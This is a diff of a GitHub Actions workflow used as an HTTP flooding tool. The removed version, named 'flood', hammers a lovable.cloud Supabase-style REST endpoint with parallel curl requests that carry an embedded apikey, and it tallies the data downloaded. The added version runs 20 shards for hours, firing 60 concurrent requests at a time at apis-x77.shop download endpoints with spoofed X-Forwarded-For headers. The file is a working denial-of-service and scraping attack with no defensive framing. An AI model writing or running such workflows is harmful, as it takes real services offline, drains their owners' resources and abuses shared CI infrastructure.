@@ -1,43 +1,26 @@
-name: dk
+name: x77
 on:
   workflow_dispatch:
-    inputs:
-      minutos:
-        default: "50"
 jobs:
-  flood:
+  hit:
     runs-on: ubuntu-latest
     timeout-minutes: 350
     strategy:
       fail-fast: false
       matrix:
-        shard: [1,2,3,4,5,6,7,8]
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - name: flood
-        env:
-          MIN: ${{ inputs.minutos }}
-          SHARD: ${{ matrix.shard }}
-        run: |
-          H='c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud'
-          K='sb_publishable_t3EAzLxHedajoHdSXWxQWw_SBmxYwgS'
-          B="https://$H/rest/v1/items?select=*&limit=1000&order=clicks.desc"
-          { echo "header = \"apikey: $K\""
-            echo 'header = "Cache-Control: no-cache"'
-            echo 'header = "Prefer: count=exact"'
-          } > c.cfg
-          for i in $(seq 0 59); do
-            echo "url = \"$B&offset=$((i + SHARD * 60))\"" >> c.cfg
-          done
-          : > out.log
-          end=$((SECONDS + MIN * 60))
+      - run: |
+          end=$((SECONDS+19500))
           while [ $SECONDS -lt $end ]; do
-            curl -s -K c.cfg -Z --parallel-max 100 --max-time 30 \
-              -o /dev/null -w '%{http_code} %{size_download}\n' >> out.log
-            echo "shard $SHARD req=$(wc -l < out.log) mb=$(awk '{s+=$2}END{printf "%.0f",s/1048576}' out.log)"
+            for i in $(seq 1 60); do
+              case $(( ${{ matrix.shard }} % 3 )) in
+                0) R="https://apis-x77.shop/api/downloads/play?url=https://youtu.be/cE4PzMonikc" ;;
+                1) R="https://apis-x77.shop/api/downloads/ytsearch?q=grilos$RANDOM" ;;
+                2) R="https://apis-x77.shop/api/downloads/play?url=https://youtu.be/cE4PzMonikc" ;;
+              esac
+              curl -s -o /dev/null -m 45 -A 'Mozilla/5.0' \
+                -H "X-Forwarded-For: 10.$((RANDOM%250)).$((RANDOM%250)).$((RANDOM%250))" "$R" &
+            done
+            wait
           done
-      - name: resumo
-        if: always()
-        run: |
-          echo "total $(wc -l < out.log) req"
-          awk '{c[$1]++; s+=$2} END{for(k in c) printf "%s %d\n", k, c[k]; printf "MB %.0f\n", s/1048576}' out.log
-          awk '{c[$1]++; s+=$2} END{for(k in c) printf "%s %d\n", k, c[k]; printf "MB %.0f\n", s/1048576}' out.log >> "$GITHUB_STEP_SUMMARY"
